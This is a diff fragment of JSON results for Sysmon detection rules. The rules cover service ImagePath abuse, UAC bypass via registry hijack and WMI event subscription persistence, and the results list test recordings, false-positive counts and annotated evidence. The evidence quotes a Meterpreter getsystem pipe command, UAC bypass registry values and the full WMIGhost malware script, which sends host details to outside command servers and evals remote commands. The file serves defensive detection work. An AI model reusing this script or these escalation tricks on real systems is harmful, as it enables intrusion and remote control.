+      "host": "win11-client-2023",
+      "record": 1018388,
+      "fields": {
+       "Image": "C:\\Windows\\system32\\services.exe",
+       "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\MBAMInstallerService\\ImagePath",
+       "Details": "\"C:\\Users\\User\\AppData\\Local\\Temp\\MBAMInstallerService.exe\""
+      }
+     }
+    ]
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 1
+   },
+   "evidence": [
+    {
+     "recording": "Privilege Escalation/sysmon_13_1_meterpreter_getsystem_NamedPipeImpersonation.evtx",
+     "record": 8574,
+     "event_id": 13,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-04-30T07:46:15.1996140Z",
+     "fields": {
+      "Image": "C:\\Windows\\system32\\services.exe",
+      "TargetObject": "HKLM\\System\\CurrentControlSet\\services\\msdhch\\ImagePath",
+      "Details": "cmd.exe /c echo msdhch > \\\\.\\pipe\\msdhch"
+     },
+     "highlight": [
+      "cmd.exe /c echo msdhch > \\\\.\\pipe\\msdhch"
+     ],
+     "note": "Meterpreter `getsystem`. The service writes one word into a pipe. The pipe's owner then copies the SYSTEM identity of the service."
+    },
+    {
+     "recording": "Defense Evasion/apt10_jjs_sideloading_prochollowing_persist_as_service_sysmon_1_7_8_13.evtx",
+     "record": 4860,
+     "event_id": 13,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-26T04:01:42.6458800Z",
+     "fields": {
+      "Image": "C:\\Windows\\system32\\services.exe",
+      "TargetObject": "HKLM\\System\\CurrentControlSet\\services\\HxUpdateServiceInfo\\ImagePath",
+      "Details": "\"C:\\Users\\IEUser\\Desktop\\info.rar\\jjs.exe\""
+     },
+     "highlight": [
+      "C:\\Users\\IEUser\\Desktop"
+     ],
+     "note": "A service with an innocent name, `HxUpdateServiceInfo`, that starts a program from a user's desktop."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 4,
+     "elasticsearch": 4,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 1,
+     "elasticsearch": 1,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 7,
+     "elasticsearch": 7,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 382,
+     "elasticsearch": 382,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 3,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "uac-bypass-registry",
+   "title": "UAC bypass through a hijacked registry key",
+   "level": "high",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1548.002"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     13
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 9,
+     "recordings_caught": 9,
+     "events": 13,
+     "events_caught": 13
+    },
+    "holdout": {
+     "recordings": 3,
+     "recordings_caught": 3,
+     "events": 4,
+     "events_caught": 4
+    }
+   },
+   "recordings": [
+    {
+     "path": "Privilege Escalation/Sysmon_13_1_UACBypass_SDCLTBypass.evtx",
+     "split": "tune",
+     "sha256": "343bf81c3dbf508432ba4b2eb2fceef7cb59653417d3e209ffb7cbd2fa485050",
+     "match": [
+      11122
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/Sysmon_13_1_UAC_Bypass_EventVwrBypass.evtx",
+     "split": "holdout",
+     "sha256": "d4abc83c9668060532b20ada82a2dfc8fd9b106be0eaea539c9d75dc7d8c8043",
+     "match": [
+      11112
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/Sysmon_UACME_33.evtx",
+     "split": "tune",
+     "sha256": "369fe7264d8d343659fb8ef0cbf9a9cc2dfff06958e2dd173dfb7ecb8d9093fd",
+     "match": [
+      5272,
+      5273
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/Sysmon_UACME_34.evtx",
+     "split": "tune",
+     "sha256": "d3b277e1165eec22392054022ed239d68adfcd654b663076fec062e20c8ea336",
+     "match": [
+      5132
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/Sysmon_UACME_45.evtx",
+     "split": "tune",
+     "sha256": "aae67b99a0b4103513bb678f9d3d5222a402a5e202d8d3fb1c6bcf085c7548fd",
+     "match": [
+      5664
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/Sysmon_UACME_53.evtx",
+     "split": "holdout",
+     "sha256": "3a6f512f47e00da769d1076fe0367c15f3f787a79cdc8909b74e04f002d3e0f9",
+     "match": [
+      5696,
+      5698
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/Sysmon_UACME_56.evtx",
+     "split": "tune",
+     "sha256": "a1f83d4189384d95693bb33ffe90f09b82d0a9ff7219bf37b51727d667be54af",
+     "match": [
+      5944,
+      5946,
+      5953,
+      5955
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/Sysmon_uacme_58.evtx",
+     "split": "tune",
+     "sha256": "40e37fb256e29dd27df7741da1443df59a688d47c295b0855cddc37a78398ffb",
+     "match": [
+      143174
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/UACME_61_Changepk.evtx",
+     "split": "holdout",
+     "sha256": "65fe36818330f6e07731e2efed639091fce4bf836673832e4b6e6092b00ffae3",
+     "match": [
+      112814
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/sysmon_13_1_compmgmtlauncherUACBypass.evtx",
+     "split": "tune",
+     "sha256": "2bf934cb66f81fd5abfa5b32c7a50159184c260401e09407513bdb59066e2e93",
+     "match": [
+      15676
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/sysmon_1_13_UACBypass_AppPath_Control.evtx",
+     "split": "tune",
+     "sha256": "8296ad4d09de6d796da8b7dc27aea2f44b261ee12b6a54ef83e2a805cd5b8b87",
+     "match": [
+      11264
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/sysmon_uacbypass_CDSSync_schtask_hijack_byeintegrity5.evtx",
+     "split": "tune",
+     "sha256": "6265ba7f12b850cf2ebcee735ee24aa26b66e757f2cfa05759c58f0a4aedf83f",
+     "match": [
+      2362767
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "Windows saves the program that the user chose for .sdb files. No elevated program reads this key",
+     "fires": false,
+     "events": 1,
+     "records": {
+      "Persistence/persistence_sysmon_11_13_1_shime_appfix.evtx": [
+       1966543
+      ]
+     }
+    }
+   ],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 216136,
+      "before": 39,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 473881,
+      "before": 138,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 175364,
+      "before": 20,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 104542,
+      "before": 8,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 66628,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 104031,
+      "before": 152,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 10929,
+      "before": 219,
+      "after": 0
+     }
+    },
+    "in_scope": 1151511,
+    "before": 576,
+    "after": 0,
+    "noise_before": [
+     {
+      "source": "vscodeusersetup-ia32-1.66.0.tmp",
+      "count": 145
+     },
+     {
+      "source": "vscodeusersetup-x64-1.71.2.tmp",
+      "count": 145
+     },
+     {
+      "source": "svchost.exe",
+      "count": 107
+     },
+     {
+      "source": "gimp-2.10.30-setup.tmp",
+      "count": 68
+     },
+     {
+      "source": "googledrivefs.exe",
+      "count": 24
+     },
+     {
+      "source": "target.exe",
+      "count": 21
+     },
+     {
+      "source": "installer.exe",
+      "count": 17
+     },
+     {
+      "source": "msiexec.exe",
+      "count": 12
+     }
+    ],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Privilege Escalation/Sysmon_13_1_UAC_Bypass_EventVwrBypass.evtx",
+     "record": 11112,
+     "event_id": 13,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-09T01:59:28.6690221Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "TargetObject": "HKU\\S-1-5-21-3583694148-1414552638-2922671848-1000_CLASSES\\mscfile\\shell\\open\\command\\(Default)",
+      "Details": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+     },
+     "highlight": [
+      "mscfile\\shell\\open\\command",
+      "powershell.exe"
+     ],
+     "note": "Event Viewer starts with high rights and looks up `mscfile` to open its console. This key makes it start PowerShell instead."
+    },
+    {
+     "recording": "Privilege Escalation/Sysmon_UACME_34.evtx",
+     "record": 5132,
+     "event_id": 13,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-08-03T09:46:48.7263047Z",
+     "fields": {
+      "Image": "C:\\Windows\\explorer.exe",
+      "TargetObject": "HKU\\S-1-5-21-3461203602-4096304019-2269080069-1000\\Environment\\windir",
+      "Details": "\"C:\\Windows\\system32\\cmd.exe\""
+     },
+     "highlight": [
+      "Environment\\windir"
+     ],
+     "note": "The same idea with an environment variable. A scheduled task with high rights expands `%windir%` and starts `cmd.exe`."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 17,
+     "elasticsearch": 17,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 14,
+     "elasticsearch": 14,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 576,
+     "elasticsearch": 576,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 4,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "wmi-event-subscription",
+   "title": "WMI event subscription that runs a command or script",
+   "level": "high",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1546.003"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     19,
+     20,
+     21
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 2,
+     "recordings_caught": 2,
+     "events": 4,
+     "events_caught": 4
+    },
+    "holdout": {
+     "recordings": 1,
+     "recordings_caught": 1,
+     "events": 2,
+     "events_caught": 2
+    }
+   },
+   "recordings": [
+    {
+     "path": "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx",
+     "split": "holdout",
+     "sha256": "6903dff9f218fa027c704c8c445b74e08b952c8d71be79bd0327f1e792d4aa01",
+     "match": [
+      4056,
+      4057
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Persistence/sysmon_20_21_1_CommandLineEventConsumer.evtx",
+     "split": "tune",
+     "sha256": "136cd2549e4944e66c6f26aabafea84011ba011982ac1cf35cde7cb52d32b358",
+     "match": [
+      16111,
+      16112
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Persistence/wmighost_sysmon_20_21_1.evtx",
+     "split": "tune",
+     "sha256": "687c5cbe9a912bd8688692489bd94bb91f0518e3008535469e4fc4e1adc59446",
+     "match": [
+      7195,
+      7197
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "The subscription is removed again after the test",
+     "fires": false,
+     "events": 6,
+     "records": {
+      "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx": [
+       4058,
+       4059,
+       4060
+      ],
+      "Persistence/sysmon_20_21_1_CommandLineEventConsumer.evtx": [
+       16120,
+       16121,
+       16123
+      ]
+     }
+    },
+    {
+     "reason": "An event filter alone starts nothing. The consumer and the binding of the same subscription are caught",
+     "fires": false,
+     "events": 2,
+     "records": {
+      "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx": [
+       4055
+      ],
+      "Persistence/sysmon_20_21_1_CommandLineEventConsumer.evtx": [
+       16115
+      ]
+     }
+    }
+   ],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     }
+    },
+    "in_scope": 0,
+    "before": 0,
+    "after": 0,
+    "noise_before": [],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Persistence/sysmon_20_21_1_CommandLineEventConsumer.evtx",
+     "record": 16111,
+     "event_id": 20,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-11T17:58:23.3406596Z",
+     "fields": {
+      "Operation": "Created",
+      "User": "IEWIN7\\IEUser",
+      "Name": " \"BotConsumer23\"",
+      "Type": "Command Line",
+      "Destination": " \"c:\\\\Windows\\\\System32\\\\cmd.exe\""
+     },
+     "highlight": [
+      "Command Line",
+      "cmd.exe"
+     ],
+     "note": "The consumer is the part that acts. This one starts `cmd.exe`."
+    },
+    {
+     "recording": "Persistence/wmighost_sysmon_20_21_1.evtx",
+     "record": 7195,
+     "event_id": 20,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-04-03T18:11:54.1784672Z",
+     "fields": {
+      "Operation": "Modified",
+      "User": "PC04\\IEUser",
+      "Name": " \"ProbeScriptFint\"",
+      "Type": "Script",
+      "Destination": " \"var sXmlUrl=\\\"http://kumardeep.sosblogs.com/The-first-blog-b1/RSS-b1-rss2-posts.htm;http://blogs.rediff.com/anilchopra/feed/;http://www.blogster.com/kapoorsunil09/profile/rss\\\";var sOwner='XDD';var MAIN=function(){$=this;$.key='W';$.sFeedUrl=sXmlUrl;$.sOwner=sOwner;$.sXmlUrl='';$.oHttp=null;$.oShell=null;$.oStream=null;$.sHostName=null;$.sOSType=null;$.sMacAddress=null;$.sURLParam=null;$.version='2.0.0';$.runtime=5000;$.oWMI=null;$._x=ActiveXObject;};MAIN.prototype={InitObjects:function(){$.oWMI=GetObject('winmgmts:{impersonationLevel=impersonate}!\\\\\\\\\\\\\\\\.\\\\\\\\root\\\\\\\\cimv2');$.oShell=new $._x('WScript.Shell');$.oStream=new $._x('ADODB.Stream');$.GetOSInfo();$.GetMacAddress();$.GenerateUrlParam();},WMI:function(sql){return $.oWMI.ExecQuery(sql);},GetOSInfo:function(){var e=new Enumerator($.WMI('Select * from Win32_OperatingSystem'));if(!e.atEnd()){var item=e.item();$.sOSType=item.Caption+item.ServicePackMajorVersion;$.sHostName=item.CSName;}},GetMacAddress:function(){var e=new Enumerator($.WMI('Select * from Win32_NetworkAdapter where PNPDeviceID like \\\\\\\"%PCI%\\\\\\\" and NetConnectionStatus=2'));if(!e.atEnd()){$.sMacAddress=e.item().MACAddress;}},GenerateUrlParam:function(){var time=new Date();$.sURLParam='cstype=server&authname=servername&authpass=serverpass&hostname='+$.sHostName+'&ostype='+$.sOSType+'&macaddr='+$.sMacAddress+'&owner='+$.sOwner+'&version='+$.version+'&runtime='+$.runtime;$.sURLParam+='&t='+time.getMinutes()+time.getSeconds();},CleanObjects:function(){$.oShell=null;$.oStream=null;var e=new Enumerator($.WMI('Select * from Win32_Process where Name=\\\\\\\"scrcons.exe\\\\\\\"'));while(!e.atEnd()){e.item().terminate();e.moveNext();}},Decode:function(sourceStr){var keycode=sourceStr.charCodeAt(0);var source=sourceStr.substr(1);var vals=source.split(',');var result='';for(var i=0;i<vals.length;i++){result+=String.fromCharCode(vals[i]^keycode);}return result;},circleDecode:function(sc){var base=sc.charCodeAt(0);var s=base-32;var r='';for(var i=1;i<sc.length;i++){var nc=sc.charCodeAt(i)-s-i+1;if(nc<32){nc=126+(nc-32)%94;}r+=String.fromCharCode(nc);}return r;},MainLoop:function(){$.oHttp=new $._x('Microsoft.XmlHttp');var feedUrlArry=$.sFeedUrl.split(';');var start=new Date();var oXml=new ActiveXObject('MSXML2.DOMDocument.3.0');for(var n=0;n<feedUrlArry.length;n++){var UrlList=new Array();var URLnum=0;try{var tstr=feedUrlArry[n].match('http://.*?\\\\\\\\.php');if(tstr!=null){UrlList[URLnum++]=tstr;}else{$.oHttp.Open('GET',feedUrlArry[n],false);$.oHttp.setRequestHeader('User-Agent','Mozilla/5.0 (Windows; U; Windows NT 5.1; rv:1.9.1) Gecko/20090624 Firefox/3.5');$.oHttp.Send();var response=$.oHttp.ResponseText.replace(/(^\\\\s*)|(\\\\s*$)/g,'');var re=/<title>@(.*)@<\\\\/title>+/g;var titleList=response.match(re);for(var i=0;i<titleList.length;i++){try{oXml.loadXML(titleList[i]);var container=oXml.getElementsByTagName('title');var tmpstr=container[0].text.match('@(.*)@');UrlList[URLnum++]=$.circleDecode(tmpstr[1]);}catch(e){}}}for(var Urlindex=0;Urlindex<UrlList.length;Urlindex++){$.sXmlUrl=UrlList[Urlindex];var runnum=360;while(runnum-->0){$.oHttp.Open('POST',$.sXmlUrl,false);$.oHttp.setRequestHeader('CONTENT-TYPE','application/x-www-form-urlencoded');$.oHttp.Send($.sURLParam);var response=$.oHttp.ResponseText.replace(/(^\\\\s*)|(\\\\s*$)/g,'');if(response.length>0){var commands=null;var container;try{oXml.loadXML(response);container=oXml.getElementsByTagName('div');for(var i=0;i<container.length;i++){if(container[i].getAttribute('id')=='0a552b5a4352'){commands=eval('('+container[i].text+')').command;}}}catch(e){}if(commands!=null){var commandresult='';for(var i=0;i<commands.length;i++){var result='no response';try{result=eval($.Decode(commands[i].value));}catch(e){}if(i>0){commandresult+=',';}commandresult+='\\\\''+commands[i].id+'\\\\':\\\\''+escape(result)+'\\\\'';}if(commandresult.length>0){commandresult='{'+commandresult+'}';$.oHttp.Open('POST',$.sXmlUrl,false);$.oHttp.setRequestHeader('CONTENT-TYPE','application/x-www-form-urlencoded');$.oHttp.Send($.sURLParam+'&command=result&commandresult='+commandresult);}}else{$.sXmlUrl='';runnum=0;}}$.runtime=(new Date()).getTime()-start.getTime();WScript.Sleep(10000);}if($.sXmlUrl.length>0){return;}}}catch(e){}}},Fire:function(){$.InitObjects();try{$.MainLoop();}catch(e){}$.CleanObjects();}};new MAIN().Fire();\""
+     },
+     "highlight": [
+      "Script",
+      "var sXmlUrl"
+     ],
+     "note": "A consumer from the WMIGhost malware. The whole script is stored in WMI, so there is no file on disk to scan."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 6,
+     "elasticsearch": 6,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 14,
+     "elasticsearch": 14,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 0,
+     "extra": 0
     }
    }
   }
